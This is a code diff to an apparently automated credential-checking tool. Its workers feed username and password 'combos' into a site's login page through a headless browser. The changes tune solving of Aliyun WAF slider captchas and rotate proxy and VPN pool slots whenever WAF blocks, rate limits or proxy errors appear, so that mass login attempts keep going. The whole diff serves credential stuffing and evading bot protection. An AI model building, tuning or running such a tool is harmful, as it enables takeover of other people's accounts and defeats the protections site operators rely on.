@@ -2952,7 +2952,7 @@ def _build_status_snapshot(
         is_rot = bool(vpn_coord.rotating) if vpn_coord else False
     vpn_info = {
         'mode': 'ufasproxy' if is_gw else ('ovpn' if (vpn_coord and vpn_coord.ovpn_files) else 'direct'),
-        'proxy_live': len(live_pool or []) if is_gw else 0,
+        'proxy_live': usable_cnt if is_gw else 0,
         'ovpn': os.path.basename(vpn_coord.cur_ovpn_cfg) if (vpn_coord and vpn_coord.cur_ovpn_cfg) else '',
         'provider': prov_name,
         'exit_ip': vpn_coord.current_ip if vpn_coord else '',
@@ -4645,16 +4645,17 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
 
         drag_count = 0
         did_resubmit_ok = False
+        slider_solve_failed = False
         if not api_result["json"]:
             for _ in range(2):
                 if api_result["had_waf"]:
-                    sl_wait_ms = 2500
+                    sl_wait_ms = 4500
                     if api_result["waf_html"]:
                         try:
                             has_nc_dom = await page.evaluate("() => !!(document.querySelector('#aliyunCaptcha-sliding-slider, .btn_slide, [id*=\"sliding\"], #waf_nc_block, script[src*=\"nocaptcha\"], script[src*=\"awsc\"]'))")
-                            sl_wait_ms = 6000 if has_nc_dom else 800
+                            sl_wait_ms = 6000 if has_nc_dom else 1800
                         except Exception:
-                            sl_wait_ms = 1200
+                            sl_wait_ms = 2000
                     try:
                         await page.wait_for_selector(
                             '#aliyunCaptcha-sliding-slider, .btn_slide, [id*="sliding-slider"]',
@@ -4676,6 +4677,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 _eff_drag_lock = drag_lock or waf_lock
                 ok_waf = await solve_waf(page, ctx, drag_lock=_eff_drag_lock, bring_front=bring_front)
                 if not ok_waf:
+                    slider_solve_failed = True
                     break
                 # Check NEW response that may have arrived during solve_waf
                 if api_result["proxy_407"] and not api_result["json"]:
@@ -4751,6 +4753,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
         res_json = api_result["json"]
         if not res_json:
             if api_result["had_waf"] or (drag_count > 0 and not did_resubmit_ok):
+                if drag_count > 0 and did_resubmit_ok and not slider_solve_failed and api_result["had_waf"]:
+                    return 'WAF', {'message': 'waf_post_405'}
                 return 'WAF', {'message': 'waf_challenge_unsolved'}
             if not req_sent.is_set():
                 try:
@@ -4806,8 +4810,22 @@ _VPNPOOL_CFG: dict = {
     'cooldown': {}, 'rotating': set(), 'tasks': set(),
     'api_url': '', 'api_token': '', 'api_lease_id': '', 'api_lease_dead': False,
     'exit_reason': '', 'lease_mode': 'vpn', 'slot_modes': [],
-    'proxy_urls': {}, 'dead_proxies': set(), 'dead_until': {}, 'rot_503': {},
+    'proxy_urls': {}, 'dead_proxies': set(), 'dead_until': {}, 'rot_503': {}, 'rot_502': {},
 }
+
+def _usable_gw_slot_count(pool: list | None) -> int:
+    """Count non-dead, non-rotating proxy slots currently usable in pool."""
+    if not pool:
+        return 0
+    rot_set = _VPNPOOL_CFG.get('rotating') or set()
+    dead_set = _VPNPOOL_CFG.get('dead_proxies') or set()
+    cnt = 0
+    for p_item in pool:
+        ppk = _proxy_key(p_item)
+        if ppk[0] in rot_set or ppk in rot_set or ppk[0] in dead_set or ppk in dead_set:
+            continue
+        cnt += 1
+    return cnt
 
 def _prune_expired_dead_proxies(now_t: float | None = None) -> int:
     """Release temporarily quarantined slots whose cooldown TTL has expired."""
@@ -4866,6 +4884,10 @@ def _sync_vpnpool_heartbeat(hres: dict | None, live_pool: list | None = None) ->
             dead_until.pop(dk, None)
         for rk in [k for k in list(rot_503) if k == pk or k == srv or (isinstance(k, tuple) and k[0] == srv)]:
             rot_503.pop(rk, None)
+        rot_502_map = _VPNPOOL_CFG.get('rot_502')
+        if isinstance(rot_502_map, dict):
+            for rk in [k for k in list(rot_502_map) if k == pk or k == srv or (isinstance(k, tuple) and k[0] == srv)]:
+                rot_502_map.pop(rk, None)
         for old_k in [k for k in list(proxy_urls) if isinstance(k, tuple) and k[0] == srv and k != pk]:
             proxy_urls.pop(old_k, None)
         proxy_urls[pk] = raw_s
@@ -5184,6 +5206,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None, force: bool = False):
 
     async def _rot_bg():
         ok_rot = False
+        n502_fail = 0
         done_cd_key = cd_key
         lk = _VPNPOOL_CFG['lock']
         if lk is None:
@@ -5199,6 +5222,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None, force: bool = False):
                 await asyncio.sleep(0.3)
             if is_api:
                 rot_503 = _VPNPOOL_CFG.setdefault('rot_503', {})
+                rot_502 = _VPNPOOL_CFG.setdefault('rot_502', {})
                 port_lbl = srv.rsplit(':', 1)[-1].split('/', 1)[0] if ':' in srv else srv
                 code, res = 0, {}
                 is_metered_px = _is_metered_slot_url(proxy)
@@ -5231,6 +5255,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None, force: bool = False):
                     if code == 200 and isinstance(res, dict) and res.get('ok'):
                         ok_rot = True
                         rot_503.pop(pk, None)
+                        rot_502.pop(pk, None)
                         _VPNPOOL_CFG.get('dead_proxies', set()).discard(pk)
                         _VPNPOOL_CFG.get('dead_proxies', set()).discard(srv)
                         if isinstance(_VPNPOOL_CFG.get('dead_until'), dict):
@@ -5246,6 +5271,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None, force: bool = False):
                             if new_p:
                                 new_pk = (new_p.get('server', ''), new_p.get('username') or '')
                                 rot_503.pop(new_pk, None)
+                                rot_502.pop(new_pk, None)
                                 _VPNPOOL_CFG.get('dead_proxies', set()).discard(new_pk)
                                 if isinstance(_VPNPOOL_CFG.get('dead_until'), dict):
                                     _VPNPOOL_CFG['dead_until'].pop(new_pk, None)
@@ -5297,6 +5323,11 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None, force: bool = False):
                 else:
                     if code != 503:
                         rot_503.pop(pk, None)
+                    if code in (502, 504, 0):
+                        n502_fail = rot_502.get(pk, 0) + 1
+                        rot_502[pk] = n502_fail
+                    else:
+                        rot_502.pop(pk, None)
                     _PROXY_FAILS[pk] = min(_PROXY_FAILS.get(pk, 0), 2)
                     _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}API slot #{port_lbl} failed to rotate{W}")
                 dbg(f"api rotate slot #{port_lbl} failed ({code}): {err_r}")
@@ -5337,7 +5368,15 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None, force: bool = False):
         except Exception as e:
             dbg(f"vpnpool rotate {cd_key} err: {e}")
         finally:
-            base_cd = (12.0 if ok_rot else 2.5) if is_api else (45.0 if ok_rot else 3.0)
+            if is_api:
+                if ok_rot:
+                    base_cd = 45.0
+                elif n502_fail >= 2:
+                    base_cd = min(30.0, 10.0 * n502_fail)
+                else:
+                    base_cd = 2.5
+            else:
+                base_cd = 45.0 if ok_rot else 3.0
             cd[done_cd_key] = time.monotonic() + (min(base_cd, 2.0) if force else base_cd)
             _VPNPOOL_CFG['rotating'].discard(rot_key)
             _VPNPOOL_CFG['rotating'].discard(srv)
@@ -6396,19 +6435,35 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     ppk = _proxy_key(p_item)
                     return _is_rot(p_item) or (ppk in _dead_until) or (ppk[0] in _dead_until)
                 _n_pool = len(pool)
-                _cands = []
-                for _off in range(1, _n_pool + 1):
-                    _ci = (pool_idx + _off) % _n_pool
-                    cand = pool[_ci]
-                    pk = _proxy_key(cand)
-                    if (not _is_dead(cand)) and (not _is_rot(cand)):
-                        if _PROXY_FAILS.get(pk, 0) < 3:
-                            _cands.append((_ci, cand, pk))
-                        elif not _is_metered_slot_url(cand):
-                            _maybe_rotate_vpnpool_slot(cand)
+                def _scan_cands():
+                    u_now = _usable_gw_slot_count(pool)
+                    out = []
+                    for _off in range(1, _n_pool + 1):
+                        _ci = (pool_idx + _off) % _n_pool
+                        cand = pool[_ci]
+                        pk = _proxy_key(cand)
+                        if (not _is_dead(cand)) and (not _is_rot(cand)):
+                            if _PROXY_FAILS.get(pk, 0) < 5 or u_now <= 1:
+                                out.append((_ci, cand, pk))
+                            elif not _is_metered_slot_url(cand):
+                                _maybe_rotate_vpnpool_slot(cand)
+                    return out
+                def _best_cand(c_list):
+                    pref = [x for x in c_list if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or c_list
+                    return min(pref, key=lambda x: (_PROXY_LOAD.get(x[2], 0), _PROXY_FAILS.get(x[2], 0)))
+                _cands = _scan_cands()
                 if _cands:
-                    _pref = [x for x in _cands if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or _cands
-                    _sel = min(_pref, key=lambda x: (_PROXY_LOAD.get(x[2], 0), _PROXY_FAILS.get(x[2], 0)))
+                    _sel = _best_cand(_cands)
+                    if attempt == 1 and _PROXY_LOAD.get(_sel[2], 0) >= 2 and any(_is_rot(c) for c in pool):
+                        _spread_end = time.monotonic() + 2.0
+                        while time.monotonic() < _spread_end and any(_is_rot(c) for c in pool):
+                            await asyncio.sleep(0.25)
+                            _cands_s = _scan_cands()
+                            if _cands_s:
+                                _sel_s = _best_cand(_cands_s)
+                                if _PROXY_LOAD.get(_sel_s[2], 0) < _PROXY_LOAD.get(_sel[2], 0):
+                                    _sel = _sel_s
+                                    break
                     pool_idx, picked = _sel[0], _sel[1]
                 if picked is None:
                     for _pk_clr in [k for k in list(_PROXY_FAILS) if k[0] not in _rot_set and k not in _rot_set and k[0] not in _dead_set and k not in _dead_set]:
@@ -6535,10 +6590,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 _ctx_dt = time.monotonic() - t_ctx0
                 if _ctx_dt >= 4.0:
                     _PERF.record_stall('proxy', _ctx_dt)
-                    if cur_proxy_info and _ctx_dt >= 8.0:
+                    if cur_proxy_info and _ctx_dt >= 12.0:
                         pk = _proxy_key(cur_proxy_info)
                         _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 1
-                        if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info):
+                        if _PROXY_FAILS[pk] >= 5 and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
                             _maybe_rotate_vpnpool_slot(cur_proxy_info)
                 return True
             except Exception as e:
@@ -6575,7 +6630,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 elif cur_proxy_info and not isinstance(e, asyncio.TimeoutError):
                     pk = _proxy_key(cur_proxy_info)
                     _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 1
-                    if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info):
+                    if _PROXY_FAILS[pk] >= 4 and not _is_metered_slot_url(cur_proxy_info):
                         _maybe_rotate_vpnpool_slot(cur_proxy_info)
                 if ('ERR_TUNNEL_CONNECTION_FAILED' in err_s or 'ERR_PROXY_CONNECTION_FAILED' in err_s) and rot_user_info:
                     bad_reg = rot_user_info.get('region', '').lower()
@@ -6750,8 +6805,11 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 return False
             if wave_limit and _checked_plus_pending() >= wave_limit:
                 return False
-            if cur_proxy_info:
-                _maybe_rotate_vpnpool_slot(cur_proxy_info)
+            if cur_proxy_info and not _is_metered_slot_url(cur_proxy_info):
+                _rpk = _proxy_key(cur_proxy_info)
+                _PROXY_FAILS[_rpk] = _PROXY_FAILS.get(_rpk, 0) + 1
+                if _PROXY_FAILS[_rpk] >= 5 and _usable_gw_slot_count(pool) > 1:
+                    _maybe_rotate_vpnpool_slot(cur_proxy_info)
             await asyncio.sleep(2.0)
             if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                 return False
@@ -6940,10 +6998,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             _w_drags = int(res_data.get('_waf_drag') or 0)
                             if _w_drags >= 2:
                                 _PROXY_WAF_STREAK[pk] = _PROXY_WAF_STREAK.get(pk, 0) + 1
-                                if _PROXY_WAF_STREAK[pk] >= 4 and (len(pool) > 1 or _VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')):
+                                if _PROXY_WAF_STREAK[pk] >= 5 and (len(pool) > 1 or _VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')):
                                     _PROXY_WAF_STREAK[pk] = 0
-                                    _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 3
-                                    if not _is_metered_slot_url(cur_proxy_info):
+                                    _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 2
+                                    if not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
                                         _maybe_rotate_vpnpool_slot(cur_proxy_info)
                                     waf_proxy_burned = True
                             else:
@@ -7102,8 +7160,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         if cur_proxy_info and (kind in ('WAF', 'RATE') or res_data.get('proxy_407') or any(k in err_low for k in ('socks', 'proxy', 'tunnel', 'timeout', 'timed_out', 'reset', 'refused', 'aborted', 'connection', 'err_'))):
                             pk = _proxy_key(cur_proxy_info)
                             _is_px_exh = bool(res_data.get('proxy_407') or err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED'))
-                            _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (3 if (_is_px_exh or err_msg == 'waf_challenge_unsolved') else 1)
-                            if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info):
+                            _is_px_tr = _is_px_exh or (_ret_pfx == '__px:')
+                            _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (3 if _is_px_exh else 1)
+                            _rot_thr = 3 if _is_px_tr else 5
+                            if _PROXY_FAILS[pk] >= _rot_thr and not _is_metered_slot_url(cur_proxy_info) and (_is_px_tr or _usable_gw_slot_count(pool) > 1):
                                 _maybe_rotate_vpnpool_slot(cur_proxy_info, force=_is_px_exh)
                         if kind in ('WAF', 'RATE') or res_data.get('proxy_407') or err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED', 'timeout_waiting_response') or any(k in err_msg for k in ('TUNNEL', 'PROXY', 'CONNECTION_FAILED')):
                             try:
@@ -7122,10 +7182,11 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             pk = _proxy_key(cur_proxy_info)
                             _PROXY_WAF_STREAK[pk] = _PROXY_WAF_STREAK.get(pk, 0) + 1
                             if _hard_waf or ctx_waf_hits >= 2 or _acct_retries[retry_key] >= 2 or _PROXY_WAF_STREAK[pk] >= 3:
-                                _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (3 if _hard_waf else 1)
-                                if (_PROXY_FAILS[pk] >= 3 or _PROXY_WAF_STREAK[pk] >= 3) and not _is_metered_slot_url(cur_proxy_info):
-                                    _PROXY_WAF_STREAK[pk] = 0
-                                    _maybe_rotate_vpnpool_slot(cur_proxy_info)
+                                _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 1
+                                if (_PROXY_FAILS[pk] >= 5 or _PROXY_WAF_STREAK[pk] >= 6) and not _is_metered_slot_url(cur_proxy_info):
+                                    if _usable_gw_slot_count(pool) > 1:
+                                        _PROXY_WAF_STREAK[pk] = 0
+                                        _maybe_rotate_vpnpool_slot(cur_proxy_info)
                         did_vpn = (await vpn_coord.on_waf_or_rate(seen_vpn_ep, 'WAF', browser_state, stats)) if (vpn_coord and _acct_retries[retry_key] in (1, 3)) else False
                         waf_mode = 'rotate' if _should_rotate_waf_ctx(did_vpn, _hard_waf, ctx_waf_hits, _acct_retries[retry_key], len(pool)) else 'waf_refresh'
                         combo_q.put_nowait((u, pw))
@@ -7138,26 +7199,31 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     elif _should_req:
                         if vpn_coord and (kind == 'RATE' or err_msg == 'timeout_waiting_response'):
                             await vpn_coord.on_waf_or_rate(seen_vpn_ep, kind or err_msg, browser_state, stats)
+                        _is_px_req = (_ret_pfx == '__px:' or bool(res_data.get('proxy_407')))
                         if cur_proxy_info and not res_data.get('proxy_407'):
                             pk = _proxy_key(cur_proxy_info)
                             _is_px_force = err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED')
                             _bump = 3 if _is_px_force else (2 if _ret_pfx == '__px:' else 1)
                             _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + _bump
-                            if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info):
+                            _req_thr = 3 if _is_px_req else 5
+                            if _PROXY_FAILS[pk] >= _req_thr and not _is_metered_slot_url(cur_proxy_info) and (_is_px_req or _usable_gw_slot_count(pool) > 1):
                                 _maybe_rotate_vpnpool_slot(cur_proxy_info, force=_is_px_force)
                         combo_q.put_nowait((u, pw))
                         requeued = True
                         combo_q.task_done()
                         done_item = True
-                        if not await _recover_ctx(my_gen, 'rotate', target_tab=tab_idx):
+                        _req_mode = 'rotate' if (_is_px_req or kind == 'RATE' or _acct_retries[retry_key] >= 2) else 'waf_refresh'
+                        if not await _recover_ctx(my_gen, _req_mode, target_tab=tab_idx):
                             raise RuntimeError(f"w{wid}_rate_rec:{_last_ctx_err}")
                         break
                     else:
                         _is_net_err = any(k in err_low for k in ('timeout', 'timed_out', 'not_loaded', 'err_', 'reset', 'refused', 'aborted', 'socks', 'connection'))
                         if cur_proxy_info and _is_net_err:
                             pk = _proxy_key(cur_proxy_info)
-                            _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (1 if 'not_loaded' in err_low else 2)
-                            if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info):
+                            _is_dom_miss = ('not_loaded' in err_low)
+                            _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (1 if _is_dom_miss else 2)
+                            _err_thr = 5 if _is_dom_miss else 3
+                            if _PROXY_FAILS[pk] >= _err_thr and not _is_metered_slot_url(cur_proxy_info) and ((not _is_dom_miss) or _usable_gw_slot_count(pool) > 1):
                                 _maybe_rotate_vpnpool_slot(cur_proxy_info)
                         if vpn_coord and _is_net_err:
                             await vpn_coord.on_waf_or_rate(seen_vpn_ep, err_msg[:20] or 'net_err', browser_state, stats)
@@ -7862,7 +7928,7 @@ async def async_main():
             assert (_parsed_api_p['server'], 'u9') in _VPNPOOL_CFG['proxy_urls']
             assert any(f"API slot #{_gw_srv.server_port} rotated" in ln for ln in _LIVE_LOGS)
             _api_cd_rem = _VPNPOOL_CFG['cooldown'].get((_parsed_api_p['server'], 'u9'), 0.0) - time.monotonic()
-            assert 0.0 < _api_cd_rem <= 15.0, f"API rotate cooldown too long: {_api_cd_rem}"
+            assert 40.0 <= _api_cd_rem <= 50.0, f"API rotate cooldown unexpected: {_api_cd_rem}"
             _VPNPOOL_CFG['cooldown'].clear()
             # Probe HTTP status parity (405 WAF block must fail just like server.py)
             assert _probe_ok_http_code(200) is True and _probe_ok_http_code(405) is False and _probe_ok_http_code(429) is False
@@ -8043,7 +8109,7 @@ async def async_main():
         'cooldown': {}, 'rotating': set(), 'tasks': set(),
         'api_url': '', 'api_token': '', 'api_lease_id': '', 'api_lease_dead': False,
         'exit_reason': '', 'lease_mode': 'vpn', 'slot_modes': [],
-        'proxy_urls': {}, 'dead_proxies': set(),
+        'proxy_urls': {}, 'dead_proxies': set(), 'dead_until': {}, 'rot_503': {}, 'rot_502': {},
     })
 
     if args.out:
@@ -8645,6 +8711,7 @@ async def async_main():
                 'dead_proxies': set(),
                 'dead_until': {},
                 'rot_503': {},
+                'rot_502': {},
             })
             if PROXY_ENABLED and _build_proxy_host_resolver_rules() != _init_resolver_rules:
                 await ensure_browser_slot(0, force_relaunch=True, stale_browser=browser_slots[0]['browser'])
